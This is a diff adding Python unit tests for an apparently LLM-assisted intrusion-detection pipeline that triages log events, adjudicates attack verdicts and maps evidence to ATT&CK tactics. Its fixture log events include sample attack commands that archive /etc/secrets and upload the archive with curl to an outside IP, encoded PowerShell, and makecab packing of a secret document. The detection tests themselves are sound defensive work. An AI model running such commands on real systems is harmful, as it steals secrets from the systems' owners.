@@ -1,0 +1,435 @@
+from __future__ import annotations
+
+import tempfile
+import time
+import unittest
+from pathlib import Path
+from unittest import mock
+
+from submission_agent.config import PipelineConfig, RuntimeEnv
+from submission_agent.env import EntityCluster, ScenarioEntityGraph
+from submission_agent.llm import (
+    BudgetTracker,
+    LLMResponse,
+    OpenAICompatClient,
+    StructuredCallResult,
+)
+from submission_agent.orchestration import (
+    END,
+    CausalLinkClaim,
+    InvestigationLedger,
+    InvestigationProposal,
+    InvestigationState,
+    ScenarioRunContext,
+    StateGraph,
+    TriageOutcome,
+    aggregate_voted_tactics,
+    build_deterministic_tactics,
+)
+from submission_agent.orchestration.nodes import (
+    adjudicate_node,
+    blindspot_audit_node,
+    build_env_node,
+    challenge_node,
+    select_deterministic_clusters,
+)
+from submission_agent.schema import CandidateHit, NormalizedEvent
+from submission_agent.tools import EvidenceBasket, ForensicToolbox
+
+
+def _make_mock_state(
+    *,
+    graph: ScenarioEntityGraph,
+    clusters: list[EntityCluster],
+    scenario_deadline: float | None = None,
+) -> InvestigationState:
+    cfg = PipelineConfig.load()
+    env = RuntimeEnv(
+        answer_path="",
+        data_path="",
+        openai_base_url="http://localhost:9999/v1",
+        openai_api_key="dummy",
+        openai_models=["deepseek-v4.1-flash", "glm-5.3", "hy4"],
+    )
+    budget = BudgetTracker(max_budget_cny=3.0, total_time_limit_seconds=600.0)
+    client = OpenAICompatClient(base_url=env.openai_base_url, api_key="dummy", budget=budget, max_retries=0)
+    graph.clusters = clusters
+    graph.cluster_by_id = {c.cluster_id: c for c in clusters}
+    ctx = ScenarioRunContext(
+        scenario_name=graph.scenario_name,
+        index_path=Path("Label_Index.json"),
+        data_dir=Path("data"),
+        config=cfg,
+        runtime_env=env,
+        budget=budget,
+        llm_client=client,
+        scenario_budget_cny=1.0,
+        scenario_deadline=scenario_deadline or (time.monotonic() + 300.0),
+        prebuilt_graph=graph,
+    )
+    state = InvestigationState(ctx=ctx)
+    state.graph = graph
+    state.basket = EvidenceBasket(graph)
+    state.basket.register_visible_clusters([c.cluster_id for c in clusters], is_initial=True)
+    state.toolbox = ForensicToolbox(graph, state.basket)
+    from submission_agent.llm import ModelRouter
+
+    state.router = ModelRouter(client=client, config=cfg, available_models=env.openai_models)
+    state.can_use_llm = True
+    state.rem_budget = 1.0
+    state.scenario_deadline = ctx.scenario_deadline
+    return state
+
+
+class TestOrchestrationAndTA(unittest.TestCase):
+    def test_state_graph_abort_routes_to_fallback(self) -> None:
+        g: StateGraph[dict[str, object]] = StateGraph()
+        g.add_node("n1", lambda s: {**s, "steps": [*s["steps"], "n1"]})
+        g.add_node("n2", lambda s: {**s, "steps": [*s["steps"], "n2"]})
+        g.add_node("fb", lambda s: {**s, "steps": [*s["steps"], "fb"]})
+        g.set_entry_point("n1")
+        g.set_fallback_node("fb")
+        g.add_edge("n1", "n2")
+        g.add_edge("n2", "fb")
+        g.add_edge("fb", END)
+
+        res = g.run({"steps": []}, should_abort=lambda _s, node: node == "n2")
+        self.assertTrue(res.aborted_to_fallback)
+        self.assertEqual(res.state["steps"], ["n1", "fb"])
+
+    def test_ledger_causal_links_and_periodic_deterministic_filter(self) -> None:
+        ledger = InvestigationLedger()
+        ledger.add_causal_link(
+            CausalLinkClaim(src_host="WKS-01.corp.local", dst_host="SRV-01.corp.local", link_type="winrm", indicator="5985")
+        )
+        self.assertIn(("wks-01", "srv-01"), ledger.linked_host_pairs())
+
+        graph = ScenarioEntityGraph("periodic-test")
+        c_per = EntityCluster(
+            cluster_id="C001",
+            hosts=["h1"],
+            start_ts=1.0,
+            end_ts=10.0,
+            score=5.0,
+            event_ids=["p1"],
+            core_witness_ids=["p1"],
+            max_rule_score=0.86,
+            cadence_tag="PERIODIC_BG",
+        )
+        graph.clusters = [c_per]
+        self.assertEqual(select_deterministic_clusters(graph), [])
+
+    def test_build_env_strong_backfill_protects_tail_stratified_slots(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            data_dir = root / "data"
+            data_dir.mkdir()
+            idx_path = root / "Label_Index.json"
+            idx_path.write_text("{}", encoding="utf-8")
+
+            graph = ScenarioEntityGraph("backfill-test")
+            clusters = []
+            for i in range(1, 81):
+                cid = f"C{i:03d}"
+                pid = f"p-{i}"
+                graph.events[pid] = NormalizedEvent(
+                    physical_id=pid,
+                    filepath="data/H/ecar.json",
+                    linenumber=i,
+                    source_type="ecar",
+                    host="h1",
+                    timestamp=1700000000.0 + i,
+                    event_type="eCAR:PROCESS:CREATE",
+                    action="CREATE",
+                    image_path=f"/bin/tool{i}",
+                )
+                clusters.append(
+                    EntityCluster(
+                        cluster_id=cid,
+                        hosts=["h1"],
+                        start_ts=1700000000.0 + i,
+                        end_ts=1700000001.0 + i,
+                        score=10.0 - i * 0.05,
+                        event_ids=[pid],
+                        core_witness_ids=[pid],
+                        max_rule_score=0.95 if i == 78 else 0.0,
+                        modalities=["ecar"],
+                    )
+                )
+            graph.clusters = clusters
+            graph.cluster_by_id = {c.cluster_id: c for c in clusters}
+
+            cfg = PipelineConfig.load()
+            cfg.enable_llm = False
+            env = RuntimeEnv("", "", "", "", [])
+            budget = BudgetTracker(max_budget_cny=0.0, total_time_limit_seconds=600.0)
+            ctx = ScenarioRunContext(
+                scenario_name="backfill-test",
+                index_path=idx_path,
+                data_dir=data_dir,
+                config=cfg,
+                runtime_env=env,
+                budget=budget,
+                llm_client=None,
+                scenario_budget_cny=0.0,
+                prebuilt_graph=graph,
+            )
+            state = InvestigationState(ctx=ctx)
+            with mock.patch.object(graph, "select_stratified_clusters", return_value=list(clusters[:75])):
+                build_env_node(state)
+            init_ids = [c.cluster_id for c in state.initial_clusters]
+            self.assertIn("C078", init_ids)
+            for tail_id in [f"C{i:03d}" for i in range(51, 76)]:
+                self.assertIn(tail_id, init_ids)
+
+    def test_blindspot_audit_benign_exit_and_escalation(self) -> None:
+        graph = ScenarioEntityGraph("bs-test")
+        ev = NormalizedEvent(
+            physical_id="raw-1",
+            filepath="data/LNX/ecar.json",
+            linenumber=1,
+            source_type="ecar",
+            host="lnx-01",
+            timestamp=1704100000.0,
+            event_type="eCAR:PROCESS:CREATE",
+            action="CREATE",
+            image_path="/usr/bin/tar",
+            command_line="tar -czf /tmp/loot.tgz /etc/secrets",
+        )
+        graph.events["raw-1"] = ev
+        graph.store.add_event(ev)
+        graph.store.finalize()
+        state = _make_mock_state(graph=graph, clusters=[])
+        dummy_resp = LLMResponse(content="{}", model="deepseek-v4.1-flash", reasoning_effort="low", prompt_tokens=10, completion_tokens=10, cost_cny=0.001)
+
+        with mock.patch.object(
+            state.router,
+            "call_structured",
+            return_value=StructuredCallResult(
+                ok=True,
+                data={"action": "finalize", "verdict": "benign", "confidence": 0.92},
+                response=dummy_resp,
+                model="deepseek-v4.1-flash",
+                cost_cny=0.001,
+            ),
+        ):
+            blindspot_audit_node(state)
+            self.assertFalse(state.blindspot_escalated)
+            self.assertIsNotNone(state.final_prediction)
+            assert state.final_prediction is not None
+            self.assertEqual(state.final_prediction.physical_id_set, [])
+
+        state2 = _make_mock_state(graph=graph, clusters=[])
+        ev2 = NormalizedEvent(
+            physical_id="raw-2",
+            filepath="data/LNX/ecar.json",
+            linenumber=2,
+            source_type="ecar",
+            host="lnx-01",
+            timestamp=1704100010.0,
+            event_type="eCAR:PROCESS:CREATE",
+            action="CREATE",
+            image_path="/usr/bin/curl",
+            command_line="curl -T /tmp/loot.tgz http://198.51.100.5/u",
+        )
+        graph.events["raw-2"] = ev2
+        graph.store.add_event(ev2)
+        graph.store.finalize()
+        a1 = state2.basket.register_event("raw-1")
+        a2 = state2.basket.register_event("raw-2")
+        with mock.patch.object(
+            state2.router,
+            "call_structured",
+            return_value=StructuredCallResult(
+                ok=True,
+                data={
+                    "action": "finalize",
+                    "verdict": "attack",
+                    "include_event_aliases": [a1, a2],
+                    "attack_summary": "LOTL archive and exfil",
+                    "confidence": 0.90,
+                },
+                response=dummy_resp,
+                model="deepseek-v4.1-flash",
+                cost_cny=0.001,
+            ),
+        ):
+            blindspot_audit_node(state2)
+            self.assertTrue(state2.blindspot_escalated)
+            self.assertEqual(set(state2.blindspot_lead_pids), {"raw-1", "raw-2"})
+
+    def test_adjudicate_strict_grounding_and_benign_dispute_supermajority(self) -> None:
+        graph = ScenarioEntityGraph("adj-test")
+        graph.events["p1"] = NormalizedEvent(
+            physical_id="p1",
+            filepath="data/H1/ecar.json",
+            linenumber=1,
+            source_type="ecar",
+            host="h1",
+            timestamp=1704100000.0,
+            event_type="eCAR:PROCESS:CREATE",
+            action="CREATE",
+            image_path="/tmp/bad",
+        )
+        c1 = EntityCluster(
+            cluster_id="C001",
+            hosts=["h1"],
+            start_ts=1704100000.0,
+            end_ts=1704100005.0,
+            score=4.0,
+            event_ids=["p1"],
+            core_witness_ids=["p1"],
+            max_rule_score=0.80,
+        )
+        state = _make_mock_state(graph=graph, clusters=[c1])
+        state.proposal = InvestigationProposal(verdict="attack", confirmed_clusters=[c1], confidence=0.8)
+        dummy_resp = LLMResponse(content="{}", model="deepseek-v4.1-flash", reasoning_effort="low", prompt_tokens=10, completion_tokens=10, cost_cny=0.001)
+
+        with mock.patch.object(
+            state.router,
+            "call_structured",
+            side_effect=[
+                StructuredCallResult(ok=True, data={"verdict": "attack", "confirmed_clusters": []}, response=dummy_resp),
+                StructuredCallResult(ok=True, data={"verdict": "benign"}, response=dummy_resp),
+                StructuredCallResult(ok=True, data={"verdict": "benign"}, response=dummy_resp),
+            ],
+        ):
+            adjudicate_node(state)
+            self.assertEqual(state.final_confirmed_ids, [])
+            self.assertEqual(state.mode, "adjudicator_benign")
+
+        state_disp = _make_mock_state(graph=graph, clusters=[c1])
+        state_disp.triage = TriageOutcome(status="attack", attack_votes=2, benign_votes=2, total_valid=4, consensus_clusters=[c1])
+        state_disp.proposal = InvestigationProposal(verdict="benign", confidence=0.85)
+        with mock.patch.object(
+            state_disp.router,
+            "call_structured",
+            side_effect=[
+                StructuredCallResult(ok=True, data={"verdict": "attack", "confirmed_clusters": ["C001"]}, response=dummy_resp),
+                StructuredCallResult(ok=True, data={"verdict": "benign"}, response=dummy_resp),
+                StructuredCallResult(ok=True, data={"verdict": "benign"}, response=dummy_resp),
+            ],
+        ):
+            adjudicate_node(state_disp)
+            self.assertEqual(state_disp.final_confirmed_ids, [])
+            self.assertEqual(state_disp.mode, "adjudicator_benign")
+
+    def test_challenge_node_runs_conditionally_with_baseline(self) -> None:
+        graph = ScenarioEntityGraph("chal-test")
+        graph.events["p1"] = NormalizedEvent(
+            physical_id="p1",
+            filepath="data/H1/ecar.json",
+            linenumber=1,
+            source_type="ecar",
+            host="h1",
+            timestamp=1704100000.0,
+            event_type="eCAR:PROCESS:CREATE",
+            action="CREATE",
+            image_path=r"C:\Tools\admin.exe",
+        )
+        c1 = EntityCluster(
+            cluster_id="C001",
+            hosts=["h1"],
+            start_ts=1704100000.0,
+            end_ts=1704100005.0,
+            score=3.5,
+            event_ids=["p1"],
+            core_witness_ids=["p1"],
+            max_rule_score=0.0,
+        )
+        state = _make_mock_state(graph=graph, clusters=[c1])
+        state.proposal = InvestigationProposal(verdict="attack", confirmed_clusters=[c1], confidence=0.8)
+        dummy_resp = LLMResponse(content="{}", model="glm-5.3", reasoning_effort="low", prompt_tokens=10, completion_tokens=10, cost_cny=0.001)
+        captured: list[str] = []
+
+        def _fake_call(**kwargs: object) -> StructuredCallResult:
+            msgs = kwargs.get("messages")
+            if isinstance(msgs, list) and len(msgs) >= 2:
+                captured.append(str(msgs[1].get("content", "")))
+            return StructuredCallResult(
+                ok=True,
+                data={"verdict": "benign", "objections": ["routine admin tool"]},
+                response=dummy_resp,
+                model="glm-5.3",
+                cost_cny=0.001,
+            )
+
+        with mock.patch.object(state.router, "call_structured", side_effect=_fake_call):
+            challenge_node(state)
+            self.assertTrue(state.challenge.ran)
+            self.assertTrue(state.challenge.conflict)
+            self.assertIn("<BASELINE_STATS>", captured[0])
+
+    def test_ta_primary_secondary_split_and_borda_diversity(self) -> None:
+        events = {
+            "p1": NormalizedEvent(
+                physical_id="p1",
+                filepath="data/H1/ecar.json",
+                linenumber=1,
+                source_type="ecar",
+                host="h1",
+                timestamp=100.0,
+                event_type="eCAR:PROCESS:CREATE",
+                action="CREATE",
+                command_line="powershell.exe -enc AAAA",
+            ),
+            "p2": NormalizedEvent(
+                physical_id="p2",
+                filepath="data/H1/sysmon.xml",
+                linenumber=1,
+                source_type="sysmon",
+                host="h1",
+                timestamp=200.0,
+                event_type="Sysmon:1",
+                action="1",
+                command_line="powershell.exe -enc BBBB",
+            ),
+            "p3": NormalizedEvent(
+                physical_id="p3",
+                filepath="data/H1/ecar.json",
+                linenumber=2,
+                source_type="ecar",
+                host="h1",
+                timestamp=300.0,
+                event_type="eCAR:PROCESS:CREATE",
+                action="CREATE",
+                command_line="makecab C:\\secret.docx C:\\temp\\s.cab",
+            ),
+        }
+        hits = {
+            "p1": [
+                CandidateHit(
+                    physical_id="p1",
+                    detector="universal_rules",
+                    rule_id="EXEC_PS_ENC",
+                    score=0.92,
+                    tactics=("TA0002", "TA0003"),
+                )
+            ]
+        }
+        det = build_deterministic_tactics(["p1", "p2", "p3"], events_by_id=events, rule_hits_by_id=hits)
+        self.assertIn("TA0002", det)
+        self.assertIn("TA0005", det)
+        self.assertNotIn("TA0003", det)
+        self.assertIn("TA0009", det)
+        self.assertEqual(det["TA0009"], ["p3"])
+
+        voted = aggregate_voted_tactics(
+            [
+                [{"ta": "TA0002", "confidence": 0.9, "evidence_aliases": ["E1", "E2"]}],
+                [{"ta": "TA0002", "confidence": 0.9, "evidence_aliases": ["E1", "E2"]}],
+                [{"ta": "TA0002", "confidence": 0.9, "evidence_aliases": ["E1", "E2"]}],
+            ],
+            alias_to_pid={"E1": "p1", "E2": "p2", "E3": "p3"},
+            confirmed_ids=["p1", "p2", "p3"],
+            events_by_id=events,
+            rule_hits_by_id=hits,
+            ta_evidence_limit=3,
+        )
+        self.assertIn("TA0002", voted)
+        self.assertIn("p1", voted["TA0002"])
+        self.assertIn("p2", voted["TA0002"])
+
+
+if __name__ == "__main__":
+    unittest.main()
